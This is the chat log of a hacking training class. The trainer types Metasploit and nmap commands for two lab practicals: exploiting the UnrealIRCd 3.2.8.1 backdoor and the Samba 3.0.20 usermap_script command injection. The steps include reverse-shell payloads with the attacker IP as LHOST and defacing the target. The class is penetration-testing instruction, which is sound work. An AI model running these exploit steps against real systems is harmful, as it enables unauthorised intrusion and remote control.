@@ -1,0 +1,90 @@
+00:25:26	HS Trainer:	https://127.0.0.1:8834/
+00:35:34	Akshay Bide:	1
+00:35:39	Pranati Sethy:	1
+00:35:40	sai karthik sastry guggilla:	1
+00:35:42	Tarini Bandi:	1
+00:35:43	subhani shaik:	1
+00:37:32	HS Trainer:	sudo service nessusd stop
+00:37:42	sai karthik sastry guggilla:	sir nesus free version has expire
+00:39:11	sai karthik sastry guggilla:	k sir
+00:43:24	subhani shaik:	With this we can find the bugs.
+00:44:41	subhani shaik:	Thank you sir
+00:48:13	Raghuveer Reddy:	Yes
+00:53:14	HS Trainer:	zerodium.com
+01:01:16	sai karthik sastry guggilla:	1
+01:01:20	Pranati Sethy:	1
+01:01:20	Akshay Bide:	1
+01:06:31	Lova Kumar:	code is written which programing  language ? is programing languages differ for Exploit and Payload ?
+01:09:15	Lova Kumar:	k sir
+01:11:50	HS Trainer:	sudo msfconsole
+01:13:49	HS Trainer:	show exploits
+01:17:01	HS Trainer:	show auxiliary
+01:19:11	HS Trainer:	show payloads
+01:27:43	HS Trainer:	show post
+01:28:51	HS Trainer:	show nops
+01:31:22	Akshay Bide:	110
+01:40:51	HS Trainer:	sudo msfconsole
+01:42:23	HS Trainer:	ping -c 3 taregtip
+01:43:41	HS Trainer:	sudo nmap -p6667 -sV targetip
+01:45:17	Raghuveer Reddy:	Received as closed state and only irc
+01:45:57	HS Trainer:	sudo nmap -O targetip
+01:46:51	sai karthik sastry guggilla:	sir it is taking time I can give -T4
+01:46:53	HS Trainer:	Replying to "Received as closed s..."
+
+if you still getting same error . just connect with deekshith . he will assist you
+01:50:04	Deekshith A:	Reacted to "if you still getting..." with 👍
+01:53:41	HS Trainer:	search CVE-2010-2075
+01:54:30	sai karthik sastry guggilla:	yes
+01:55:31	HS Trainer:	use exploit/unix/irc/unreal_ircd_3281_backdoor
+01:56:38	HS Trainer:	show options
+01:58:39	HS Trainer:	set RHOSTS taregtip
+02:00:16	HS Trainer:	show payloads
+02:03:10	HS Trainer:	set payload cmd/unix/reverse
+02:03:22	HS Trainer:	show payloads
+02:03:24	HS Trainer:	set payload cmd/unix/reverse
+02:09:04	HS Trainer:	sudo ifconfig eth0
+02:09:48	HS Trainer:	set LHOST kalilinuxip
+02:11:39	HS Trainer:	exploit
+02:12:01	Akshay Bide:	1
+02:12:13	Lova Kumar:	1
+02:14:44	HS Trainer:	echo you are hacked by godzilla > godhacker.txt
+02:15:13	subhani shaik:	is it lan level attack?
+02:17:14	subhani shaik:	Thank you sir
+02:20:25	HS Trainer:	break for 10 minutes
+02:20:41	sai karthik sastry guggilla:	sir send the complete text
+02:21:12	HS Trainer:	Practical 1:Exploiting Linux or Unix OS using unreal irc software binded to port 6667 using smiley backdoor vulnerability1. sudo msfconsole2. ping -c 3 taregtip3. sudo nmap -p6667 -sV targetip4. sudo nmap -O targetip5. visit cvedetails.com and search for unrealirc in firefox browser3. come back to msfconsole and executesearch CVE-2010-20754. use exploit/unix/irc/unreal_ircd_3281_backdoor5. show options6. set RHOSTS targetip7. show payloads8. set payload cmd/unix/reverse9. sudo ifconfig eth010. set LHOST kalilinuxip (attackerip)11. exploit
+02:29:37	Akshay Bide:	how get get disconnected from target system?
+02:29:44	Akshay Bide:	after hack
+02:29:54	HS Trainer:	Replying to "after hack"
+
+I will show. let me finish
+02:30:05	Akshay Bide:	okay
+02:33:19	HS Trainer:	sudo msfconsole
+02:34:57	HS Trainer:	ping -c 3 targetip
+02:35:42	HS Trainer:	sudo nmap -sS -p139,445 -sV
+02:35:48	HS Trainer:	sudo nmap -sS -p139,445 -sV targetip
+02:38:03	HS Trainer:	locate *.nse |grep smb
+02:40:14	HS Trainer:	sudo nmap -sS -p139,445 -sV --script smb-os-discovery.nse targetip
+02:40:55	Javed P:	yes sir
+02:40:56	sai karthik sastry guggilla:	yes sir
+02:40:58	Pranati Sethy:	YES
+02:40:58	subhani shaik:	yes sir
+02:41:00	Raghuveer Reddy:	Yes
+02:41:10	Akshay Bide:	yes sir it will be helpful
+02:43:59	HS Trainer:	samba smbd 3.0.20 debian
+02:45:13	HS Trainer:	https://www.cvedetails.com/vulnerability-list/vendor_id-102/product_id-171/version_id-406020/Samba-Samba-3.0.20.html
+02:49:01	HS Trainer:	search cve-2007-2447
+02:51:19	HS Trainer:	use exploit/multi/samba/usermap_script
+02:53:02	HS Trainer:	show options
+02:53:34	HS Trainer:	set RHOSTS targetip
+02:54:13	HS Trainer:	set RPORT 445
+02:55:41	Akshay Bide:	could we able to exploit two ports at onces?
+02:56:09	HS Trainer:	exploit
+02:56:39	Akshay Bide:	okay
+02:56:56	Javed P:	still uses last exploit Started reverse TCP handler
+03:04:25	Akshay Bide:	1
+03:04:33	Prem Aditya Dhulipala:	1
+03:05:06	Akshay Bide:	139
+03:06:33	Akshay Bide:	1
+03:10:03	HS Trainer:	Practical 2:Exploiting Unix / Linux OS using samba smbd 3.0.20 software hosted on port 445 and port 139 using command injection vulnerability:1. sudo msfconsole2. ping -c 3 targetip3. sudo nmap -sS -p139,445 -sV targetip4. sudo nmap -sS -p139,445 -sV --script smb-os-discovery.nse targetip5. open cvedetails.com and search for samba smbd 3.0.20 Debian 6. come back to msfconsole and type:search cve-2007-24477. use exploit/multi/samba/usermap_script8. show options9. set RHOSTS targetip10. set RPORT 44511. exploit
+03:10:34	Akshay Bide:	it was great session
